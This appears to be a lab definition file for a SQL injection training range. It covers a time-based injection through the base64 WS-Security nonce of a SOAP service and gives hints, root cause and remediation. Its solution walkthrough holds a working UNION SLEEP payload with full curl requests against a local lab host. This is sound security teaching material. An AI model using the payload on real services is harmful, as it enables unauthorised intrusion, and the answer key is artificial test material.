@@ -1,0 +1,109 @@
+# SOAP-07 — WS-Security nonce replay check
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-07
+order: 39
+title: WS-Security nonce replay check
+category: soap-api
+technique: time
+api: soap
+difficulty: Advanced
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: 'The injection point is inside the WS-Security header: the base64 nonce of a UsernameToken.'
+scenario: Every ReplenishmentService request carries a WS-Security UsernameToken with a base64 <code>wsse:Nonce</code>.
+  To stop replays the service decodes the nonce and looks it up in the audit log before it checks the password, with a string-built
+  query. The answer is the same whatever the lookup finds.
+objective: Make the nonce replay check run for at least {threshold} seconds.
+application:
+  feature: soap.wss.nonce
+  feature_name: Supplier SOAP WS-Security nonce replay check
+  route: POST /soap/ReplenishmentService (WS-Security header)
+  parameter: wsse:Nonce (base64, decoded)
+  query_context: String literal in WHERE action = 'wss.nonce' AND details = '…' (one COUNT(*) column)
+  verbose_errors: false
+  entry_point: /soap/ReplenishmentService
+completion:
+  validator: slow_statement
+  condition: The injected statement ran for at least the configured threshold, measured by the shop.
+  evidence: The shop times the replay-check query itself; {threshold} seconds or more completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- TIM-01 helps.
+learning_objectives:
+- Build a WS-Security UsernameToken and change its fields, not only the SOAP body.
+- Encode a payload in base64 where the protocol expects binary data.
+accounts:
+- username: sandbox.supplier
+  password: NxSandbox-2024
+  role: Supplier sandbox account (SOAP)
+  you: true
+hints:
+- Send the same request twice with the same nonce. What does the service say the second time?
+- 'The nonce is base64 of any bytes. Decode it the way the service does: what reaches the replay check is text.'
+- One column is counted. <code>UNION SELECT SLEEP(…)</code> runs once.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A normal request with a random nonce, then the same nonce again, which is refused as a replay:'
+    code: |-
+      NONCE=$(head -c 16 /dev/urandom | base64)
+      curl -s -b "$C" "$SHOP/soap/ReplenishmentService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:replenishment:2024#GetReplenishmentPlan"' --data-binary @- <<XML
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:rep="urn:nexamart:supplier:replenishment:2024"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>sandbox.supplier</wsse:Username><wsse:Password>NxSandbox-2024</wsse:Password>
+          <wsse:Nonce>$NONCE</wsse:Nonce>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body><rep:GetReplenishmentPlan><rep:storeCode>BOS-SEA</rep:storeCode></rep:GetReplenishmentPlan></soap:Body>
+      </soap:Envelope>
+      XML
+      # send the same request again with the same $NONCE
+  - text: 'The nonce is decoded and looked up. Encode a quote and a sleeping UNION as the nonce:'
+    code: |-
+      NONCE=$(printf '%s' "x' UNION SELECT SLEEP(6)-- -" | base64 -w0)
+      curl -s -b "$C" "$SHOP/soap/ReplenishmentService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:replenishment:2024#GetReplenishmentPlan"' --data-binary @- <<XML
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:rep="urn:nexamart:supplier:replenishment:2024"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>sandbox.supplier</wsse:Username><wsse:Password>NxSandbox-2024</wsse:Password>
+          <wsse:Nonce>$NONCE</wsse:Nonce>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body><rep:GetReplenishmentPlan><rep:storeCode>BOS-SEA</rep:storeCode></rep:GetReplenishmentPlan></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: The answer arrives about six seconds later, an ordinary plan. Solved.
+source_to_sink:
+- 'Source: wsse:Nonce (base64, decoded) — sent to POST /soap/ReplenishmentService (any operation).'
+- 'Feature: Supplier SOAP WS-Security nonce replay check.'
+- The service base64-decodes the nonce before the replay check, so the decoded text reaches the query.
+- While this lab runs in vulnerable mode the service dispatches to nonce_seen() in vulnerable/api_soap.py; otherwise the
+  parameterised nonce_seen() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE action = ''wss.nonce'' AND details = ''…'')
+  and executed by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The injected statement ran for at least the configured threshold, measured by the shop.'
+root_cause: 'The replay check builds its SQL statement by inserting the decoded nonce into the query text. Security headers
+  are input like the body: base64 is an encoding, and the bytes behind it are whatever the sender chose.'
+remediation: 'Bind the nonce (or its hash) as a driver parameter, as nonce_seen() in repositories/api.py does, and use a
+  WS-Security library rather than hand-written checks. Defence in depth: statement timeouts (here <code>LAB_MAX_QUERY_SECONDS</code>)
+  and a least-privilege database account per application.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-07
+  vulnerable: nexamart.storefront.vulnerable.api_soap.nonce_seen
+  secure: nexamart.storefront.repositories.api.nonce_seen
+regression_test: tests/test_labs.py::x_soap07
